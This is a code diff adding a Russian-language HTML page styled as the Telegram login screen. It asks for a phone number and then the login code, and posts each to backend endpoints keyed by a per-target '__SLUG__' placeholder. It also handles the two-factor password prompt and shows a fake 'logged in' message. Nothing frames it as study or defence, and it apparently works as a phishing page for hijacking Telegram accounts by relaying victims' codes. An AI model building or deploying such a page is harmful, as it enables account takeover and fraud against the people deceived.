@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Telegram</title>
+  <style>
+    * { box-sizing: border-box; font-family: -apple-system, sans-serif; }
+    body { background: #17212b; color: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
+    .card { background: #1f2c3a; padding: 30px 20px; border-radius: 12px; width: 90%; max-width: 350px; text-align: center; }
+    .logo { width: 60px; height: 60px; border-radius: 50%; background: #2aabee; margin: 0 auto 20px; display: flex; justify-content: center; align-items: center; font-size: 30px; }
+    input { width: 100%; padding: 12px; background: #17212b; border: 1px solid #2b3a48; border-radius: 8px; color: #fff; margin-bottom: 15px; font-size: 16px; outline: none; }
+    button { width: 100%; padding: 12px; background: #2aabee; border: none; border-radius: 8px; color: #fff; font-size: 16px; font-weight: bold; cursor: pointer; }
+    .err { color: #e74c3c; font-size: 14px; margin-top: 10px; min-height: 20px; }
+    .hide { display: none; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">✈</div>
+    <h2 id="title" style="margin-top:0;">Вход в Telegram</h2>
+    <div id="step1">
+      <input type="tel" id="phone" placeholder="+7 999 123-45-67">
+      <button onclick="sendPhone()">Далее</button>
+    </div>
+    <div id="step2" class="hide">
+      <input type="text" id="code" placeholder="Код из Telegram">
+      <button onclick="sendCode()">Войти</button>
+    </div>
+    <div class="err" id="err"></div>
+  </div>
+  <script>
+    const SLUG = '__SLUG__';
+    async function sendPhone() {
+      const phone = document.getElementById('phone').value.trim();
+      if (phone.length < 6) return document.getElementById('err').innerText = 'Введите номер';
+      document.getElementById('err').innerText = '';
+      const r = await fetch('/api/send-code/' + SLUG, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({ phone }) });
+      document.getElementById('step1').classList.add('hide');
+      document.getElementById('step2').classList.remove('hide');
+      document.getElementById('title').innerText = 'Введите код';
+    }
+    async function sendCode() {
+      const code = document.getElementById('code').value.trim();
+      if (code.length < 4) return document.getElementById('err').innerText = 'Введите код';
+      const r = await fetch('/api/verify-code/' + SLUG, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({ code }) });
+      const j = await r.json();
+      if (j.ok) {
+        document.getElementById('title').innerText = 'Успешно';
+        document.getElementById('step2').innerHTML = '<p>Вы вошли в аккаунт.</p>';
+      } else {
+        document.getElementById('err').innerText = j.error === '2FA' ? 'Нужен пароль' : 'Неверный код';
+      }
+    }
+  </script>
+</body>
+</html>
